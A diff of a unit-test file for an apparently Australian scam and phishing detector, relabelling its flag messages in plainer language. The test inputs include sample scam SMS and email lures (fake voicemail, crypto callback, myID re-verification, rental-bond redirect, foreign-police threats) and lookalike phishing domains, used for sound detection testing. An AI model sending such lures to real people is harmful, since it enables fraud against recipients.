-    expect(result.flags.some((f) => f.includes("Investment group recruitment"))).toBe(true);
+    expect(result.flags.some((f) => f.includes("Invites you to a group for investment tips"))).toBe(true);
   });
 
   it("does not trip the investment-group composite on a single benign signal (#76)", () => {
     const result = checkSms("Join our investment group for our free weekly newsletter.");
-    expect(result.flags.some((f) => f.includes("Investment group recruitment"))).toBe(false);
+    expect(result.flags.some((f) => f.includes("Invites you to a group for investment tips"))).toBe(false);
   });
 
   it("flags .zip, .mov and .lat TLDs (D6 / #77)", () => {
     for (const host of ["https://invoice-download.zip", "https://voicemail.mov", "https://claim-now.lat"]) {
       const result = checkUrl(host);
-      expect(result.flags.some((f) => f.includes("top-level domain"))).toBe(true);
+      expect(result.flags.some((f) => f.includes("The web address ends in"))).toBe(true);
     }
   });
 
   it("detects the ACMA 'Unverified' label override tactic (D7 / #78)", () => {
     const result = checkSms("NAB: this message may appear as Unverified due to a carrier update — it is genuine.");
-    expect(result.flags.some((f) => f.includes("'Unverified' label override"))).toBe(true);
+    expect(result.flags.some((f) => f.includes("Tells you to ignore an 'Unverified' label"))).toBe(true);
   });
 });
 
@@ -1365,13 +1365,13 @@ describe("threat-intel roadmap 2026-07-12 (#80-#85)", () => {
     for (const host of ["https://qantas-points-verify.xyz/login", "https://velocity-rewards.site"]) {
       const result = checkUrl(host);
       expect(result.score).toBeGreaterThanOrEqual(45);
-      expect(result.flags.some((f) => f.includes("Impersonates"))).toBe(true);
+      expect(result.flags.some((f) => f.includes("in a web address that isn't theirs"))).toBe(true);
     }
   });
 
   it("does not flag the real qantas.com.au domain (#81)", () => {
     const result = checkUrl("https://www.qantas.com.au/frequent-flyer");
-    expect(result.flags.some((f) => f.includes("Impersonates"))).toBe(false);
+    expect(result.flags.some((f) => f.includes("in a web address that isn't theirs"))).toBe(false);
   });
 
   it("flags Amazon and YouTube fake-recruiter SMS brand mentions (D3 / #82)", () => {
@@ -1462,7 +1462,7 @@ describe("threat-intel roadmap 2026-07-12 (#80-#85)", () => {
   it("detects crypto-exchange TOAD callback lures (D6 / #123)", () => {
     const coinspot = checkSms("Your CoinSpot account has been suspended. Call 1800 555 222 immediately.");
     expect(coinspot.verdict).toBe("likely_scam");
-    expect(coinspot.flags.some((f) => f.includes("never ring customers"))).toBe(true);
+    expect(coinspot.flags.some((f) => f.includes("Wants you to phone a crypto company"))).toBe(true);
 
     const swyftx = checkSms("Swyftx security: suspicious login detected. Contact support on 1300 111 222.");
     expect(swyftx.verdict).toBe("likely_scam");
@@ -1470,24 +1470,24 @@ describe("threat-intel roadmap 2026-07-12 (#80-#85)", () => {
 
   it("does not fire crypto TOAD without a callback number (#123 FP guard)", () => {
     const result = checkSms("Your CoinSpot deposit of $50 has cleared.");
-    expect(result.flags.some((f) => f.includes("never ring customers"))).toBe(false);
+    expect(result.flags.some((f) => f.includes("Wants you to phone a crypto company"))).toBe(false);
   });
 
   it("detects fake voicemail notification lures (D5 / #122)", () => {
     const withUrl = checkSms("You have 1 new voicemail. Listen here: https://abc.ngrok-free.app/vm");
-    expect(withUrl.flags.some((f) => f.includes("Fake voicemail"))).toBe(true);
+    expect(withUrl.flags.some((f) => f.includes("Says you have a new voicemail"))).toBe(true);
     expect(withUrl.verdict).toBe("likely_scam");
 
     // No URL — the lure still registers on its own.
     const noUrl = checkSms("You have 2 unheard voicemails. Tap to listen.");
-    expect(noUrl.flags.some((f) => f.includes("Fake voicemail"))).toBe(true);
+    expect(noUrl.flags.some((f) => f.includes("Says you have a new voicemail"))).toBe(true);
 
     const missedCall = checkSms("Missed call notification: click to listen to your voicemail");
-    expect(missedCall.flags.some((f) => f.includes("Fake voicemail"))).toBe(true);
+    expect(missedCall.flags.some((f) => f.includes("Says you have a new voicemail"))).toBe(true);
 
     // checkEmail inherits the signal via its checkSms delegation.
     const email = checkEmail("You have a new voicemail message waiting. Listen: https://vm-portal.xyz");
-    expect(email.flags.some((f) => f.includes("Fake voicemail"))).toBe(true);
+    expect(email.flags.some((f) => f.includes("Says you have a new voicemail"))).toBe(true);
   });
 
   // The quantity and adjective words are each optional, and the pattern was
@@ -1503,7 +1503,7 @@ describe("threat-intel roadmap 2026-07-12 (#80-#85)", () => {
     "You have new voicemail",
     "You  have  a  new  voicemail",
   ])("reads %j as a voicemail lure whatever the optional words (D5 / #122)", (text) => {
-    expect(checkSms(text).flags.some((f) => f.includes("Fake voicemail"))).toBe(true);
+    expect(checkSms(text).flags.some((f) => f.includes("Says you have a new voicemail"))).toBe(true);
   });
 
   it("does not flag conversational voicemail mentions (#122 FP guard)", () => {
@@ -1514,7 +1514,7 @@ describe("threat-intel roadmap 2026-07-12 (#80-#85)", () => {
       "Can you check voicemail when you get a sec?",
     ]) {
       const result = checkSms(text);
-      expect(result.flags.some((f) => f.includes("Fake voicemail"))).toBe(false);
+      expect(result.flags.some((f) => f.includes("Says you have a new voicemail"))).toBe(false);
       expect(result.verdict).toBe("safe");
     }
   });
@@ -1527,12 +1527,12 @@ describe("threat-intel roadmap 2026-07-12 (#80-#85)", () => {
       "This attachment includes a QR code to scan.",
       "The attached document has a QR code.",
     ]) {
-      expect(checkSms(text).flags.some((f) => f.includes("quishing"))).toBe(true);
+      expect(checkSms(text).flags.some((f) => f.includes("Asks you to scan a QR code"))).toBe(true);
     }
 
     // checkEmail inherits the signal via its checkSms delegation.
     const email = checkEmail("See attached invoice. The attachment contains a QR code.");
-    expect(email.flags.some((f) => f.includes("quishing"))).toBe(true);
+    expect(email.flags.some((f) => f.includes("Asks you to scan a QR code"))).toBe(true);
   });
 
   it("still catches the original 'scan the QR code' phrasings (#113 regression)", () => {
@@ -1540,7 +1540,7 @@ describe("threat-intel roadmap 2026-07-12 (#80-#85)", () => {
       "Please scan the QR code in the attached PDF to verify your invoice.",
       "Please find attached. Scan the QR code in the attachment.",
     ]) {
-      expect(checkSms(text).flags.some((f) => f.includes("quishing"))).toBe(true);
+      expect(checkSms(text).flags.some((f) => f.includes("Asks you to scan a QR code"))).toBe(true);
     }
   });
 
@@ -1551,7 +1551,7 @@ describe("threat-intel roadmap 2026-07-12 (#80-#85)", () => {
       "The attachment contains a summary of last quarter.",
     ]) {
       const result = checkSms(text);
-      expect(result.flags.some((f) => f.includes("quishing"))).toBe(false);
+      expect(result.flags.some((f) => f.includes("Asks you to scan a QR code"))).toBe(false);
       expect(result.verdict).toBe("safe");
     }
   });
@@ -1563,7 +1563,7 @@ describe("threat-intel roadmap 2026-07-12 (#80-#85)", () => {
 
   it("detects celebrity/ASIC-claim investment bait keywords (D6 / #85)", () => {
     const result = checkSms("Exclusive investment opportunity: guaranteed returns, verified by ASIC. Double your money.");
-    expect(result.flags.some((f) => f.includes("reward language"))).toBe(true);
+    expect(result.flags.some((f) => f.includes("Talks about a prize or reward"))).toBe(true);
     expect(result.flags.some((f) => f.includes("guaranteed returns"))).toBe(true);
   });
 });
@@ -1572,7 +1572,7 @@ describe("threat-intel roadmap 2026-07-26 (#102, #104, #106)", () => {
   // ── #104: named fraudulent AI trading platforms ─────────────────────────────
   it("flags a named fraudulent investment platform in an SMS (D4 / #104)", () => {
     const result = checkSms("Join Quantum AI now — automated trading, sign up in 2 minutes.");
-    expect(result.flags.some((f) => f.includes("fraudulent investment platform"))).toBe(true);
+    expect(result.flags.some((f) => f.includes("Names a known investment scam"))).toBe(true);
     expect(result.flags.some((f) => f.includes("quantum ai"))).toBe(true);
     expect(result.verdict).toBe("likely_scam");
   });
@@ -1580,60 +1580,60 @@ describe("threat-intel roadmap 2026-07-26 (#102, #104, #106)", () => {
   it("flags each ASIC-named platform variant (D4 / #104)", () => {
     for (const name of ["Immediate Edge", "Immediate X3", "Bitcoin Era", "Quantum Trade Wave"]) {
       const result = checkSms(`I made $8000 with ${name} last week, want in?`);
-      expect(result.flags.some((f) => f.includes("fraudulent investment platform"))).toBe(true);
+      expect(result.flags.some((f) => f.includes("Names a known investment scam"))).toBe(true);
     }
   });
 
   it("flags a named platform in pasted free text (D4 / #104)", () => {
     const result = checkCustom("Advertisement: Immediate Connect — the AI that trades crypto for you.");
-    expect(result.flags.some((f) => f.includes("fraudulent investment platform"))).toBe(true);
+    expect(result.flags.some((f) => f.includes("Names a known investment scam"))).toBe(true);
   });
 
   it("does not flag ordinary text that merely mentions AI or bitcoin (D4 / #104)", () => {
     const result = checkSms("Our team is building an AI feature and researching bitcoin fees.");
-    expect(result.flags.some((f) => f.includes("fraudulent investment platform"))).toBe(false);
+    expect(result.flags.some((f) => f.includes("Names a known investment scam"))).toBe(false);
   });
 
   // ── #106: myID forced re-registration phishing ──────────────────────────────
   it("flags a myID digital-identity re-registration lure (D6 / #106)", () => {
     const result = checkSms("Your digital identity verification has expired. Re-verify now to keep your myGov access.");
-    expect(result.flags.some((f) => f.includes("re-registration lure"))).toBe(true);
+    expect(result.flags.some((f) => f.includes("never ask for this out of the blue"))).toBe(true);
   });
 
   it("flags a suspended-myID variant that omits an agency name (D6 / #106)", () => {
     const result = checkSms("Notice: myID has been suspended. Complete your identity verification to restore access.");
-    expect(result.flags.some((f) => f.includes("re-registration lure"))).toBe(true);
+    expect(result.flags.some((f) => f.includes("never ask for this out of the blue"))).toBe(true);
   });
 
   it("does not flag an incidental mention of identity in ordinary copy (D6 / #106)", () => {
     const result = checkSms("Thanks for updating your profile — your details are saved.");
-    expect(result.flags.some((f) => f.includes("re-registration lure"))).toBe(false);
+    expect(result.flags.some((f) => f.includes("never ask for this out of the blue"))).toBe(false);
   });
 
   // ── #102: TOAD / callback phishing email ────────────────────────────────────
   it("flags a Norton fake-invoice callback email with a charge and no link (D2 / #102)", () => {
     const email = "Your Norton Antivirus subscription has been renewed and $349.99 has been charged to your account. Call 1-800-555-0142 to cancel this charge or dispute the payment.";
     const result = checkEmail(email);
-    expect(result.flags.some((f) => f.includes("Fake subscription callback scam"))).toBe(true);
+    expect(result.flags.some((f) => f.includes("Looks like a fake bill that wants you to call"))).toBe(true);
     expect(result.verdict).toBe("likely_scam");
   });
 
   it("flags a McAfee dispute variant just over the amount threshold (D2 / #102)", () => {
     const email = "McAfee invoice INV-0024819: you have been billed $299 for your annual plan. To dispute this charge, call our billing team immediately.";
     const result = checkEmail(email);
-    expect(result.flags.some((f) => f.includes("Fake subscription callback scam"))).toBe(true);
+    expect(result.flags.some((f) => f.includes("Looks like a fake bill that wants you to call"))).toBe(true);
   });
 
   it("does not flag a genuine Norton renewal email that links back to the vendor (D2 / #102)", () => {
     const email = "Your Norton subscription renews for $349.99. Manage or cancel your plan anytime at https://my.norton.com/account.";
     const result = checkEmail(email);
-    expect(result.flags.some((f) => f.includes("Fake subscription callback scam"))).toBe(false);
+    expect(result.flags.some((f) => f.includes("Looks like a fake bill that wants you to call"))).toBe(false);
   });
 
   it("falls back to the softer flag for two brands without an amount (D2 / #102)", () => {
     const email = "Notice regarding your McAfee and Norton subscriptions. To cancel this subscription, call the number below.";
     const result = checkEmail(email);
-    expect(result.flags.some((f) => f.includes("Possible fake invoice callback scam"))).toBe(true);
+    expect(result.flags.some((f) => f.includes("May be a fake bill that wants you to call"))).toBe(true);
   });
 });
 
@@ -1645,7 +1645,7 @@ describe("threat-intel roadmap 2026-07-26 (#101, #103, #105)", () => {
       "verify-now.lol", "secure-login.monster",
     ]) {
       const result = checkUrl(`https://${host}/login`);
-      expect(result.flags.some((f) => f.includes("Dodgy top-level domain"))).toBe(true);
+      expect(result.flags.some((f) => f.includes("The web address ends in"))).toBe(true);
     }
   });
 
@@ -1656,7 +1656,7 @@ describe("threat-intel roadmap 2026-07-26 (#101, #103, #105)", () => {
 
   it("does not flag an ordinary .com.au retailer (D1 / #101)", () => {
     const result = checkUrl("https://www.woolworths.com.au/shop/browse/specials");
-    expect(result.flags.some((f) => f.includes("Dodgy top-level domain"))).toBe(false);
+    expect(result.flags.some((f) => f.includes("The web address ends in"))).toBe(false);
   });
 
   // ── Interisle Phishing Landscape 2025 re-sourcing (2026-08-29) ─────────────
@@ -1665,7 +1665,7 @@ describe("threat-intel roadmap 2026-07-26 (#101, #103, #105)", () => {
   it("flags .xin and .bond, both 100% maliciously registered (Interisle 2025)", () => {
     for (const host of ["mygov-verify.xin", "auspost-redelivery.bond"]) {
       const result = checkUrl(`https://${host}/login`);
-      expect(result.flags.some((f) => f.includes("Dodgy top-level domain"))).toBe(true);
+      expect(result.flags.some((f) => f.includes("The web address ends in"))).toBe(true);
     }
   });
 
@@ -1675,14 +1675,14 @@ describe("threat-intel roadmap 2026-07-26 (#101, #103, #105)", () => {
       const result = checkUrl(`https://${host}/`);
       expect(result.verdict).toBe("suspicious");
       expect(result.score).toBe(30);
-      expect(result.flags.some((f) => f.includes("Dodgy top-level domain"))).toBe(true);
+      expect(result.flags.some((f) => f.includes("The web address ends in"))).toBe(true);
     }
   });
 
   it("does not flag .work as .works, or .info as a substring of other entries (#475)", () => {
     const result = checkUrl("https://calendly.com/some-org/interview");
     expect(result.verdict).toBe("safe");
-    expect(result.flags.some((f) => f.includes("Dodgy top-level domain"))).toBe(false);
+    expect(result.flags.some((f) => f.includes("The web address ends in"))).toBe(false);
   });
 
   // ── 2026-11-22 sweep #544 (.garden), 2026-11-29 sweep #550 (.qpon/.help) ──
@@ -1694,7 +1694,7 @@ describe("threat-intel roadmap 2026-07-26 (#101, #103, #105)", () => {
       const result = checkUrl(`https://${host}/`);
       expect(result.verdict, host).toBe("suspicious");
       expect(result.score, host).toBe(30);
-      expect(result.flags.some((f) => f.includes("Dodgy top-level domain")), host).toBe(true);
+      expect(result.flags.some((f) => f.includes("The web address ends in")), host).toBe(true);
     }
   });
 
@@ -1710,7 +1710,7 @@ describe("threat-intel roadmap 2026-07-26 (#101, #103, #105)", () => {
   it("does not flag a legitimate domain merely containing garden, help or qpon (#544, #550)", () => {
     for (const host of ["www.selfhelp.org.au", "www.kitchengarden.com.au", "www.groupon.com.au"]) {
       const result = checkUrl(`https://${host}/`);
-      expect(result.flags.some((f) => f.includes("Dodgy top-level domain")), host).toBe(false);
+      expect(result.flags.some((f) => f.includes("The web address ends in")), host).toBe(false);
     }
   });
 
@@ -1741,7 +1741,7 @@ describe("threat-intel roadmap 2026-07-26 (#101, #103, #105)", () => {
     for (const text of scams) {
       const cards = (await analyzeContent(text)).filter((i) => i.kind === "url");
       expect(cards, `expected a URL card for: ${text}`).toHaveLength(1);
-      expect(cards[0].result.flags.some((f) => f.includes("Dodgy top-level domain")), text).toBe(true);
+      expect(cards[0].result.flags.some((f) => f.includes("The web address ends in")), text).toBe(true);
     }
   });
 
@@ -1757,7 +1757,7 @@ describe("threat-intel roadmap 2026-07-26 (#101, #103, #105)", () => {
   it("does not flag a legitimate domain merely containing the new TLD strings", () => {
     for (const host of ["www.jamesbond.com.au", "vixin.com.au"]) {
       const result = checkUrl(`https://${host}/`);
-      expect(result.flags.some((f) => f.includes("Dodgy top-level domain"))).toBe(false);
+      expect(result.flags.some((f) => f.includes("The web address ends in"))).toBe(false);
     }
   });
 
@@ -1861,7 +1861,7 @@ describe("threat-intel roadmap 2026-07-26 (#101, #103, #105)", () => {
     const result = checkSms(
       "This is the Beijing police. You are subject to a money laundering investigation and an arrest warrant has been issued. Do not tell anyone. Call us immediately."
     );
-    expect(result.flags.some((f) => f.includes("foreign police or government authority"))).toBe(true);
+    expect(result.flags.some((f) => f.includes("another country's police"))).toBe(true);
     expect(result.verdict).toBe("likely_scam");
   });
 
@@ -1871,13 +1871,13 @@ describe("threat-intel roadmap 2026-07-26 (#101, #103, #105)", () => {
       "Embassy of China", "Chinese customs", "Chinese authorities",
     ]) {
       const result = checkSms(`Notice from the ${authority}: your case requires a security deposit.`);
-      expect(result.flags.some((f) => f.includes("foreign police or government authority"))).toBe(true);
+      expect(result.flags.some((f) => f.includes("another country's police"))).toBe(true);
     }
   });
 
   it("flags foreign-authority threat language as urgency (D3 / #103)", () => {
     const result = checkSms("Final notice: a deportation notice has been filed and your visa will be cancelled.");
-    expect(result.flags.some((f) => f.includes("Urgency language"))).toBe(true);
+    expect(result.flags.some((f) => f.includes("Uses words that push you to act"))).toBe(true);
   });
 
   it("flags a consulate impersonation targeting a student visa holder (D3 / #103)", () => {
@@ -1889,7 +1889,7 @@ describe("threat-intel roadmap 2026-07-26 (#101, #103, #105)", () => {
 
   it("does not flag ordinary travel or news copy mentioning China (D3 / #103)", () => {
     const result = checkSms("Our flight to Shanghai is booked and the visa paperwork is done.");
-    expect(result.flags.some((f) => f.includes("foreign police or government authority"))).toBe(false);
+    expect(result.flags.some((f) => f.includes("another country's police"))).toBe(false);
   });
 
   // ── #105: rental/property bond redirect fraud ───────────────────────────────
@@ -1897,7 +1897,7 @@ describe("threat-intel roadmap 2026-07-26 (#101, #103, #105)", () => {
     const result = checkSms(
       "Hi, please note our agency has updated bank details for rental bond collection. New BSB: 062-111 Acc: 12345678. Please transfer your $4,200 bond today."
     );
-    expect(result.flags.some((f) => f.includes("Property bond fraud pattern"))).toBe(true);
+    expect(result.flags.some((f) => f.includes("Asks about bank details for a rental bond"))).toBe(true);
     expect(result.verdict).toBe("likely_scam");
   });
 
@@ -1905,17 +1905,17 @@ describe("threat-intel roadmap 2026-07-26 (#101, #103, #105)", () => {
     const result = checkSms(
       "Your tenancy application was approved. Please pay the holding deposit $500 to our new account details (BSB changed last week): BSB 012-345 Acc 987654321."
     );
-    expect(result.flags.some((f) => f.includes("Property bond fraud pattern"))).toBe(true);
+    expect(result.flags.some((f) => f.includes("Asks about bank details for a rental bond"))).toBe(true);
   });
 
   it("does not fire the composite on rental context alone (D5 / #105)", () => {
     const result = checkSms("Reminder: your lease agreement is due for renewal next month.");
-    expect(result.flags.some((f) => f.includes("Property bond fraud pattern"))).toBe(false);
+    expect(result.flags.some((f) => f.includes("Asks about bank details for a rental bond"))).toBe(false);
   });
 
   it("does not fire the composite on a bank-detail mention alone (D5 / #105)", () => {
     const result = checkSms("Your account number ending 4821 has been updated in our system.");
-    expect(result.flags.some((f) => f.includes("Property bond fraud pattern"))).toBe(false);
+    expect(result.flags.some((f) => f.includes("Asks about bank details for a rental bond"))).toBe(false);
   });
 
   // ── Changed-payment-details signal ──────────────────────────────────────────
@@ -1926,7 +1926,7 @@ describe("threat-intel roadmap 2026-07-26 (#101, #103, #105)", () => {
   // catches invoice/BEC redirect fraud that had no rental context and
   // previously scored nothing at all.
   const redirectFlag = (r: { flags: string[] }) =>
-    r.flags.some((f) => f.includes("presented as recently changed"));
+    r.flags.some((f) => f.includes("Says the payment details have changed"));
 
   it.each([
     "Property manager: lease agreement finalised, updated bank details attached, pay today.",
@@ -1992,7 +1992,7 @@ describe("analyzeContent — shortened URLs when expansion is unavailable", () =
 
     const cards = await analyzeContent("https://bit.ly/no-transport-card");
     const urlCard = cards.find((c) => c.kind === "url");
-    expect(urlCard?.result.flags.some((f) => f.includes("could not be checked"))).toBe(true);
+    expect(urlCard?.result.flags.some((f) => f.includes("couldn't check where it goes"))).toBe(true);
   });
 
   it("also says so when expansion was attempted and failed", async () => {
@@ -2007,7 +2007,7 @@ describe("analyzeContent — shortened URLs when expansion is unavailable", () =
 
     const cards = await analyzeContent("https://bit.ly/failed-expansion-card");
     const urlCard = cards.find((c) => c.kind === "url");
-    expect(urlCard?.result.flags.some((f) => f.includes("could not be checked"))).toBe(true);
+    expect(urlCard?.result.flags.some((f) => f.includes("couldn't check where it goes"))).toBe(true);
   });
 
   it("does not claim a destination was checked when none was resolved", async () => {
@@ -2022,7 +2022,7 @@ describe("analyzeContent — shortened URLs when expansion is unavailable", () =
     // The base "URL shortener detected — hides the real destination" warning
     // still fires and should; what must NOT appear is the expansion flag
     // naming a destination we never resolved.
-    expect(urlCard?.result.flags.some((f) => f.includes("Shortened URL expanded"))).toBe(false);
+    expect(urlCard?.result.flags.some((f) => f.includes("We followed the shortened link"))).toBe(false);
     expect(urlCard?.result.expandedUrl).toBeUndefined();
   });
 });
@@ -2062,7 +2062,7 @@ describe("the clamp row", () => {
 
     expect(raw).toBeLessThanOrEqual(urlCard!.result.score);
     expect(signals.some((x) => x.source === "score")).toBe(false);
-    expect(urlCard?.result.flags.some((f) => /capped at/.test(f))).toBe(false);
+    expect(urlCard?.result.flags.some((f) => /score stops at/.test(f))).toBe(false);
   });
 });
 
@@ -2086,7 +2086,7 @@ describe("Australia Post brand impersonation (gap 3)", () => {
   // match on the substring pass rather than the label-word one.
   it("flags the brand when it sits in a subdomain, not the registrable label", () => {
     const r = checkUrl("http://auspost-redelivery.secure-track.top/pay", undefined, "AU");
-    expect(r.flags.some((f) => f.includes('Impersonates "auspost"'))).toBe(true);
+    expect(r.flags.some((f) => f.includes('Uses the name "auspost" in a web address'))).toBe(true);
     expect(r.verdict).toBe("likely_scam");
   });
 
@@ -2096,7 +2096,7 @@ describe("Australia Post brand impersonation (gap 3)", () => {
     // also the teachable half.
     const r = checkUrl("http://auspost-redelivery.secure-track.top/pay", undefined, "AU");
     const row = r.flags.find((f) => f.includes("auspost"))!;
-    expect(row).toContain('Impersonates "auspost" in the domain name');
+    expect(row).toContain('Uses the name "auspost" in a web address');
   });
 
   it.each([
@@ -2107,7 +2107,7 @@ describe("Australia Post brand impersonation (gap 3)", () => {
     // suffix allowlist — .com.au is a two-part suffix, so the label is
     // "auspost" and the brand owns it.
     const r = checkUrl(url, undefined, "AU");
-    expect(r.flags.some((f) => f.includes("Impersonates"))).toBe(false);
+    expect(r.flags.some((f) => f.includes("in a web address that isn't theirs"))).toBe(false);
     expect(r.verdict).toBe("safe");
   });
 
@@ -2119,7 +2119,7 @@ describe("Australia Post brand impersonation (gap 3)", () => {
     // substrings: "start"+"rack" and "aupostal" would otherwise be +45 brand
     // hits. Same failure mode the pack documents for "velocity" and "ahm".
     const r = checkUrl(url, undefined, "AU");
-    expect(r.flags.some((f) => f.includes("Impersonates"))).toBe(false);
+    expect(r.flags.some((f) => f.includes("in a web address that isn't theirs"))).toBe(false);
   });
 
   it.each([
@@ -2127,7 +2127,7 @@ describe("Australia Post brand impersonation (gap 3)", () => {
     "http://aupost-redelivery.cyou/x",
   ])("still catches the squat shape on a boundary: %s", (url) => {
     const r = checkUrl(url, undefined, "AU");
-    expect(r.flags.some((f) => f.includes("Impersonates"))).toBe(true);
+    expect(r.flags.some((f) => f.includes("in a web address that isn't theirs"))).toBe(true);
   });
 
   it.each([
@@ -2135,7 +2135,7 @@ describe("Australia Post brand impersonation (gap 3)", () => {
     "https://netbank-giveaway.com/enter",
   ])("catches a netbank lookalike logon domain: %s", (url) => {
     const r = checkUrl(url, undefined, "AU");
-    expect(r.flags.some((f) => f.includes('Impersonates "netbank"'))).toBe(true);
+    expect(r.flags.some((f) => f.includes('Uses the name "netbank" in a web address'))).toBe(true);
     expect(r.verdict).toBe("likely_scam");
   });
 
@@ -2146,13 +2146,13 @@ describe("Australia Post brand impersonation (gap 3)", () => {
     // The reason "netbank" is word-matched rather than substring-matched:
     // "netbanking" is what several non-AU banks call their own genuine logon.
     const r = checkUrl(url, undefined, "AU");
-    expect(r.flags.some((f) => f.includes("Impersonates"))).toBe(false);
+    expect(r.flags.some((f) => f.includes("in a web address that isn't theirs"))).toBe(false);
     expect(r.verdict).toBe("safe");
   });
 
   it("leaves the real NetBank logon path alone", () => {
     const r = checkUrl("https://www.my.commbank.com.au/netbank/Logon/Logon.aspx", undefined, "AU");
-    expect(r.flags.some((f) => f.includes("Impersonates"))).toBe(false);
+    expect(r.flags.some((f) => f.includes("in a web address that isn't theirs"))).toBe(false);
     expect(r.verdict).toBe("safe");
   });
 
@@ -2176,7 +2176,7 @@ describe("small-fee payment lure (gap 2)", () => {
   // details entered to pay it are the actual take.
   it("scores a token fee attached to a payment demand", () => {
     const r = checkSms(ARTIFACT_SAMPLE, undefined, "AU");
-    expect(r.flags.some((f) => f.startsWith("Small-fee payment lure"))).toBe(true);
+    expect(r.flags.some((f) => f.startsWith("Asks you to pay a small fee"))).toBe(true);
   });
 
   it("matches a written fee without a currency symbol", () => {
@@ -2185,7 +2185,7 @@ describe("small-fee payment lure (gap 2)", () => {
       undefined,
       "AU",
     );
-    expect(r.flags.some((f) => f.startsWith("Small-fee payment lure"))).toBe(true);
+    expect(r.flags.some((f) => f.startsWith("Asks you to pay a small fee"))).toBe(true);
   });
 
   it.each([
@@ -2201,14 +2201,14 @@ describe("small-fee payment lure (gap 2)", () => {
     // 45 and "$1,250.00" as 1 — the largest demands were the ones called too
     // small to question. Whole-number matching is what these pin.
     const r = checkSms(text, undefined, "AU");
-    expect(r.flags.some((f) => f.startsWith("Small-fee payment lure"))).toBe(false);
+    expect(r.flags.some((f) => f.startsWith("Asks you to pay a small fee"))).toBe(false);
   });
 
   it("matches an administration fee, the wording the lure actually uses", () => {
     // "admin(?:in)?" was a typo: it matched a nonexistent "adminin fee" and
     // missed this.
     const r = checkSms("Your parcel is held pending an administration fee of $3.20.", undefined, "AU");
-    expect(r.flags.some((f) => f.startsWith("Small-fee payment lure"))).toBe(true);
+    expect(r.flags.some((f) => f.startsWith("Asks you to pay a small fee"))).toBe(true);
   });
 
   it.each([
@@ -2219,7 +2219,7 @@ describe("small-fee payment lure (gap 2)", () => {
     // release something. Without this split the Netflix notice scored 20 and
     // carried the lure flag.
     const r = checkSms(text, undefined, "AU");
-    expect(r.flags.some((f) => f.startsWith("Small-fee payment lure"))).toBe(false);
+    expect(r.flags.some((f) => f.startsWith("Asks you to pay a small fee"))).toBe(false);
   });
 
   it.each([
@@ -2229,7 +2229,7 @@ describe("small-fee payment lure (gap 2)", () => {
   ])("leaves ordinary commerce alone: %s", (text) => {
     // A price is not a payment demand — the fee framing is what separates them.
     const r = checkSms(text, undefined, "AU");
-    expect(r.flags.some((f) => f.startsWith("Small-fee payment lure"))).toBe(false);
+    expect(r.flags.some((f) => f.startsWith("Asks you to pay a small fee"))).toBe(false);
     expect(r.verdict).toBe("safe");
   });
 });
@@ -2240,7 +2240,7 @@ describe("return-threat urgency phrasing (gap 4)", () => {
     // trips four urgency phrases and the flag quotes only the first three, so
     // the row it renders is no evidence either way about this one.
     const r = checkSms("Pay now or it's returned to the depot.", undefined, "AU");
-    const urgency = r.flags.find((f) => f.startsWith("Urgency language detected"))!;
+    const urgency = r.flags.find((f) => f.startsWith("Uses words that push you to act"))!;
     expect(urgency).toContain("or it's returned");
   });
 
@@ -2253,7 +2253,7 @@ describe("return-threat urgency phrasing (gap 4)", () => {
     // at the entry point, so a direct checkSms call sits below the fold and
     // would test the wrong layer.
     const cards = await analyzeContent("Pay now or it\u2019s returned to the depot.", undefined, "AU");
-    const urgency = cards[0].result.flags.find((f) => f.startsWith("Urgency language detected"));
+    const urgency = cards[0].result.flags.find((f) => f.startsWith("Uses words that push you to act"));
     expect(urgency).toBeDefined();
     expect(urgency!).toContain("or it's returned");
   });
